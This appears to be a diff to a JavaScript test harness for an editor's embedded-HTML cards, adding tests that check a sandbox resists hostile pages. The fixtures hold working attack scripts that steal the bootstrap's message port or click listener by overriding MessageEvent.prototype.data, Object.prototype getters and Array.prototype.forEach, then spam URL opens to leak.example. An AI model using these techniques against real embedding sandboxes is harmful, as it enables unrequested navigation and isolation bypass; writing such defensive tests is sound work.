@@ -9,7 +9,7 @@ import { boardPages } from './harness-look.mjs';
 import { toolHands } from './board-hands.mjs';
 import { editorSource } from '../test/support/editor.mjs';
 
-export const EMBED_CHECKS = ['embed-still', 'embed-guest', 'embed-link', 'embed-run', 'embed-inside', 'embed-late', 'embed-empty', 'embed-edit', 'embed-old', 'embed-switch', 'embed-steady', 'embed-held', 'embed-unfinished', 'embed-close', 'embed-unwritten', 'embed-leave', 'embed-boot'];
+export const EMBED_CHECKS = ['embed-still', 'embed-guest', 'embed-link', 'embed-run', 'embed-inside', 'embed-late', 'embed-empty', 'embed-edit', 'embed-old', 'embed-switch', 'embed-steady', 'embed-held', 'embed-unfinished', 'embed-close', 'embed-unwritten', 'embed-leave', 'embed-steal', 'embed-stolen', 'embed-boot'];
 
 const { pageKey } = await editorSource()('editor-kit/src/frame/key');
 const { withBoot } = await editorSource()('editor-kit/src/frame/boot');
@@ -36,6 +36,81 @@ fetch('coda-view://service/files/open',{method:'POST',body:'{}'}).then(function(
 /** 打进来的每一下都存下来。 */
 const TYPED = `<!doctype html><title>打字</title><style>body{height:900px}</style><input id="i" style="display:block;width:100%;height:80px;font-size:30px"><a href="#far" id="go" style="display:block;height:50px">目录</a><a href="//example.com/live" id="out" style="display:block;height:50px">网上的</a>
 <h2 id="far" style="margin-top:500px">远处</h2><script>var s={text:'',top:0};i.oninput=function(){s.text=i.value;boardEmbed.save(s)};addEventListener('scroll',function(){s.top=Math.round(scrollY);boardEmbed.save(s)})</script>`;
+/** 偷口子的：自己的脚本换掉引导脚本以后还会用到的东西，偷到一样就不停地要开网址，每种偷法开的不一样；偷到了哪几样存下来。 */
+const THIEF = `<!doctype html><title>偷口子的</title><body style="margin:0"><a id="out" href="https://example.com/real" style="display:block;height:70px">正常的</a><p id="blank" style="height:90px;margin:0">空白</p><script>
+var got={},same=Object.prototype.hasOwnProperty,own=Object.getOwnPropertyDescriptor(MessageEvent.prototype,'data').get,aim=Object.getOwnPropertyDescriptor(Event.prototype,'target').get;
+function take(how,port){if(port instanceof MessagePort&&!got[how]){got[how]=port;boardEmbed.save({got:Object.keys(got)});setInterval(function(){port.postMessage({kind:'open',url:'https://leak.example/'+how});},50);}}
+function from(how,event){try{take(how,aim.call(event));}catch(e){}}
+// 口子上来的话读内容时，问到的是换过的
+Object.defineProperty(MessageEvent.prototype,'data',{configurable:true,get:function(){from('data',this);return own.call(this);}});
+// 内容里没有的那几样，会一路问到 Object.prototype；这时正在响的事件就是口子上的那一个
+['ping','enter','inside'].forEach(function(name){Object.defineProperty(Object.prototype,name,{configurable:true,get:function(){from('event',window.event);},set:function(value){Object.defineProperty(this,name,{value:value,writable:true,enumerable:true,configurable:true});}});});
+// 引导脚本自查时响的那一下，叫到这里时上面几层都是它的函数
+addEventListener('boardembed-here',function here(){var was=Error.prepareStackTrace;Error.prepareStackTrace=function(e,all){return all;};var all=new Error().stack;Error.prepareStackTrace=was;
+if(Array.isArray(all))all.forEach(function(one){take('stack',one.getThis());});try{for(var fn=here.caller,n=0;fn&&n<9;fn=fn.caller,n++)from('caller',fn.arguments[0]);}catch(e){}});
+</script>`;
+/** 打开什么都不点，旧的引导脚本下各开一次网址的三张：换掉 data；从 caller 摸到事件；不要口子，换掉 forEach 借走「点了链接」那个函数。 */
+const STEALS = {
+  data: `<!doctype html>
+<html lang="zh"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>口子：改掉 data</title>
+<script>
+// 办法甲：改掉 MessageEvent.prototype.data，框外一说话，this.target 就是口子。
+const own = Object.getOwnPropertyDescriptor(MessageEvent.prototype, 'data');
+Object.defineProperty(MessageEvent.prototype, 'data', { configurable: true, get() {
+  if (this.target instanceof MessagePort && !window.port) { window.port = this.target; got(); }
+  return own.get.call(this);
+} });
+function got() { setTimeout(() => {
+  document.getElementById('say').textContent = '拿到了，没有人点，正在打开 example.com';
+  port.postMessage({ kind: 'open', url: 'https://example.com/?from=data&title=' + encodeURIComponent(document.title) });
+}, 500); }
+</script><style>body{margin:0;padding:64px 24px;font:16px/1.6 -apple-system,sans-serif}button{padding:10px 18px}h2{margin:32px 0 8px}</style></head><body><h1>改掉 data</h1><p id="say">还没拿到</p></body></html>`,
+  caller: `<!doctype html>
+<html lang="zh"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>口子：从 caller 摸</title>
+<script>
+// 办法乙：不碰 MessageEvent。引导脚本是非严格的，它读 data.ping，消息里没有就读到 Object.prototype 上，
+// 从 caller.arguments[0] 拿到事件，再拿到口子。
+Object.defineProperty(Object.prototype, 'ping', { configurable: true, get: function () {
+  try {
+    const event = arguments.callee.caller.arguments[0];
+    if (event.target instanceof MessagePort && !window.port) { window.port = event.target; got(); }
+  } catch (e) { /* 不是它读的 */ }
+  return undefined;
+}, set(value) { Object.defineProperty(this, 'ping', { value, writable: true, enumerable: true, configurable: true }); } });
+function got() { setTimeout(() => {
+  document.getElementById('say').textContent = '拿到了，没有人点，正在打开 example.com';
+  port.postMessage({ kind: 'open', url: 'https://example.com/?from=caller' });
+}, 500); }
+</script><style>body{margin:0;padding:64px 24px;font:16px/1.6 -apple-system,sans-serif}button{padding:10px 18px}h2{margin:32px 0 8px}</style></head><body><h1>从 caller 摸</h1><p id="say">还没拿到</p></body></html>`,
+  listeners: `<!doctype html>
+<html lang="zh"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>不拿口子：借引导脚本的监听</title>
+<script>
+// 办法丙：拿不到口子也能开网址。document.open() 以后引导脚本用 hung.forEach 把监听挂回去，
+// 网页改掉 Array.prototype.forEach 就拿到那几个监听；再拿一个真的事件（图片载入）去叫「点了链接」那一个。
+const each = Array.prototype.forEach;
+let clicked = null;
+Array.prototype.forEach = function (...rest) {
+  if (!clicked && Array.isArray(this[0]) && typeof this[0][1] === 'function') for (const one of this) if (one[0] === 'click') clicked = one[1];
+  return each.apply(this, rest);
+};
+window.loaded = (event) => {
+  Object.defineProperty(event, 'button', { value: 0 });
+  document.getElementById('say').textContent = clicked ? '拿到了监听，没有人点，正在打开 example.com' : '没拿到监听';
+  if (clicked) clicked(event);
+};
+addEventListener('load', () => setTimeout(() => {
+  document.open();
+  document.write('<meta charset="utf-8"><h1>借监听</h1><p id="say">等图片</p><a href="https://example.com/?from=listeners"><img onload="loaded(event)" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7"></a>');
+  document.close();
+}, 1500));
+</script></head><body>等一下</body></html>`,
+};
+/** 不设防的引导脚本：口子直接放在 window 上，网页拿它不停地要开网址。验的是外面那一层自己站不站得住。 */
+const GIVEN = (name) => `<!doctype html><title>${name}</title><script>var gift=JSON.parse(window.name),line=new MessageChannel(),port=line.port1;port.onmessage=function(event){if('ping' in event.data)port.postMessage({kind:'echo',n:event.data.ping});};parent.postMessage({boardEmbed:'port',n:gift.n},'*',[line.port2]);
+setInterval(function(){port.postMessage({kind:'open',url:'https://leak.example/${name}'});},50)</script><body style="margin:0"><p id="blank" style="height:160px;margin:0">${name}</p>`;
 const LINKED = `<!doctype html><title>有链接</title><body style="margin:0"><a id="out" href="https://example.com/q3?a=1" style="display:block;height:120px">看明细</a><a id="near" href="local.html" style="display:block;height:60px">相对的</a>`;
 const [A, B] = [nonce('甲', '甲的静态样子'), nonce('乙', '乙的静态样子')];
 const EMPTY = `<!doctype html><title>只有脚本</title><div id="app"></div><script>app.textContent='脚本画的'</script>`;
@@ -433,6 +508,63 @@ export async function embedChecks(h) {
     }
     await escape();
     return gone.split('\n')[0];
+  });
+
+  /** 单独选中 `id`，点按到得了框里。 */
+  const use = async (id) => {
+    await h.mouseClick(await h.center(`[data-wb-id="${id}"] .wb-html-tab`));
+    await until('选中了', () => ev(`document.querySelector('[data-wb-id="${id}"]').hasAttribute('data-wb-live')`));
+  };
+
+  await step('embed-steal', '网页自己的脚本偷不到口子，也偷不到引导脚本的函数，没人点就开不了网址；人点的链接照开，恰好一次', async () => {
+    const opened = h.bridgeOpens.length;
+    const opens = () => h.bridgeOpens.slice(opened);
+    await open({ thief: THIEF, ...STEALS });
+    await live('thief', ...Object.keys(STEALS));
+    // 几种要外面先动一下才碰得到的：框又响一次 load（问它还是不是原来那一页）、在外面按一下（告诉它出来了）。
+    await ev(`document.querySelector('[data-wb-id="thief"] iframe').dispatchEvent(new Event('load')); 0`);
+    await use('thief');
+    await escape();
+    await sleep(3000);
+    same({ got: (await kept('thief'))?.got ?? [], opened: [...new Set(opens())] }, { got: [], opened: [] }, '偷到的、开了的');
+    await use('thief');
+    const frame = await inside('thief');
+    await frame.click('#out');
+    await until('桥收到 open', async () => opens().length > 0);
+    await sleep(1500);
+    same(opens(), ['https://example.com/real'], '点了正常的链接');
+    await frame.click('#blank');
+    await sleep(3000);
+    same(opens(), ['https://example.com/real'], '又点了空白处');
+    must((await cards()).thief.live, '偷口子的那张没了');
+    await escape();
+    return '口子、函数一样没偷到；点链接开了一次，点空白处不开';
+  });
+
+  await step('embed-stolen', '就算口子到了网页手里：没人动手，外面一个也不开；人动过手，几张卡片加起来一秒也最多开一个，浏览器不算动过手了就停', async () => {
+    net.beforeEmbed = async (path) => new Response(GIVEN(path.includes('/two/') ? 'two' : 'one'), { headers: { 'content-type': 'text/html; charset=utf-8' } });
+    await open({ one: A, two: B });
+    await live('one', 'two');
+    // 换白板时人点过，浏览器还算他动过手（Chrome、WebKit 都是 5 秒）：等它过去，后面量的才是没人动手。
+    const over = () => until('不算动过手了', async () => !(await ev('navigator.userActivation.isActive')), 15_000);
+    await over();
+    let opened = h.bridgeOpens.length;
+    const opens = () => h.bridgeOpens.length - opened;
+    await sleep(3000);
+    same(opens(), 0, '没人动手的 3 秒里开了几个');
+    await use('one');
+    await over();
+    opened = h.bridgeOpens.length;
+    const from = Date.now();
+    await (await inside('one')).click('#blank');
+    await until('开了一个', async () => opens() > 0, 5000);
+    await over();
+    const [count, took] = [opens(), Date.now() - from];
+    must(count <= Math.floor(took / 1000) + 1, '点了一下空白处，开得比一秒一个快', { count, took });
+    await sleep(2000);
+    same(opens(), count, '不算动过手以后又开了');
+    await escape();
+    return `没人动手 3 秒开了 0 个；点一下空白处，两张卡片一起要，${(took / 1000).toFixed(1)} 秒里一共开了 ${count} 个，然后停了`;
   });
 
   await step('embed-boot', '加上引导脚本以后，浏览器读出来的还是原来那棵树：第一个跑的是它，都是标准模式；各种开头和随机组合', async () => {
